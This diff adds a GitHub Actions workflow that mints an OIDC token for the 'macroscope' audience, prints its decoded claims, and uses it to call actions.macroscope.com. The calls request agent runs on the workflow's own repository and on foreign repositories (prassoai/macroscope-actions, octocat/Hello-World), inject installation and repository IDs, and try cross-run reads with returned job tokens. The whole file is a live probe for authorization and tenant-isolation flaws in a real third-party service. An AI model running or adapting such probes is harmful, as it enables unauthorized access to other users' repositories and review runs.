@@ -1,0 +1,63 @@
+name: i4612-oidc-probe
+on:
+  push:
+  workflow_dispatch:
+permissions:
+  id-token: write
+  contents: read
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    steps:
+      - name: probe
+        run: |
+          OIDC=$(curl -sS -H "Authorization: Bearer ${ACTIONS_ID_TOKEN_REQUEST_TOKEN}" "${ACTIONS_ID_TOKEN_REQUEST_URL}&audience=macroscope" | jq -r .value)
+          export OIDC
+          python3 - <<'PY'
+          import os, json, base64, urllib.request, urllib.error, time
+          oidc=os.environ['OIDC']
+          print('OIDC_LEN', len(oidc))
+          t=oidc.split('.')[1]; t+='='*(-len(t)%4)
+          claims=json.loads(base64.urlsafe_b64decode(t))
+          print('CLAIMS', json.dumps({k:claims.get(k) for k in ['iss','aud','sub','repository','repository_owner','event_name','ref','sha','workflow_ref','run_id']}, default=str))
+          def gh(url):
+              req=urllib.request.Request(url, headers={'User-Agent':'i4612','Accept':'application/vnd.github+json'})
+              with urllib.request.urlopen(req, timeout=30) as r: return json.loads(r.read())
+          own_sha=gh('https://api.github.com/repos/antonyoww/ritual-chain-workshop/commits?per_page=1')[0]['sha']
+          print('OWN_SHA', own_sha)
+          foreign={'prassoai/macroscope-actions':'5ffc27dc4aa49b9e750892d5ae92e4fbd0f40f0f','octocat/Hello-World':'7fd1a60b01f91b314f59955a4e4d4e80d8edf11d'}
+          res={}
+          def post(tag, repo, sha, extra=None):
+              body={'repository':repo,'review':{'kind':'cra'},'agent':'Release Audit','commit':sha,'idempotencyDiscriminator':'i4612-%s-%d'%(tag,int(time.time()*1000))}
+              if extra: body.update(extra)
+              data=json.dumps(body).encode()
+              req=urllib.request.Request('https://actions.macroscope.com/api/v1/github-actions/agent-runs', data=data, headers={'Authorization':'Bearer '+oidc,'X-Macroscope-Action-Version':'v1','Content-Type':'application/json','Accept':'application/json','User-Agent':'i4612'}, method='POST')
+              try:
+                  with urllib.request.urlopen(req, timeout=60) as r:
+                      code=r.status; txt=r.read().decode('utf-8','replace'); hdrs=dict(r.headers)
+              except urllib.error.HTTPError as e:
+                  code=e.code; txt=e.read().decode('utf-8','replace'); hdrs=dict(e.headers)
+              except Exception as e:
+                  code=None; txt=str(e); hdrs={}
+              print('RESULT', tag, 'CODE', code, 'XREQID', hdrs.get('X-Request-Id') or hdrs.get('X-Request-ID'), 'BODY', txt[:600])
+              res[tag]=(code,txt)
+              time.sleep(0.5)
+          post('own','antonyoww/ritual-chain-workshop',own_sha)
+          post('foreign_actions','prassoai/macroscope-actions',foreign['prassoai/macroscope-actions'])
+          post('foreign_hello','octocat/Hello-World',foreign['octocat/Hello-World'])
+          post('fields','antonyoww/ritual-chain-workshop',own_sha,{'repositoryId':1355306876,'installationId':169643578,'githubActionsAgentRunsWebEnabled':True})
+          post('approx_own','antonyoww/ritual-chain-workshop',own_sha,{'review':{'kind':'approvability'},'base':own_sha,'pullRequest':1})
+          for tag,(code,txt) in list(res.items()):
+              try: j=json.loads(txt)
+              except Exception: j={}
+              jt=j.get('jobToken') or j.get('job_token'); rid=j.get('runId') or j.get('run_id')
+              print('RUN', tag, 'rid', rid, 'jt_len', len(jt or ''))
+              if jt and rid:
+                  for label,ru in [('ownrun',rid),('crossrun','00000000-0000-0000-0000-000000000000')]:
+                      req=urllib.request.Request('https://actions.macroscope.com/api/v1/github-actions/agent-runs/'+ru, headers={'Authorization':'Bearer '+jt,'X-Macroscope-Action-Version':'v1','Accept':'application/json','User-Agent':'i4612'})
+                      try:
+                          with urllib.request.urlopen(req, timeout=60) as r: c=r.status; b=r.read().decode('utf-8','replace')
+                      except urllib.error.HTTPError as e: c=e.code; b=e.read().decode('utf-8','replace')
+                      except Exception as e: c=None; b=str(e)
+                      print('STATUS', tag, label, 'CODE', c, 'BODY', b[:500])
+          PY
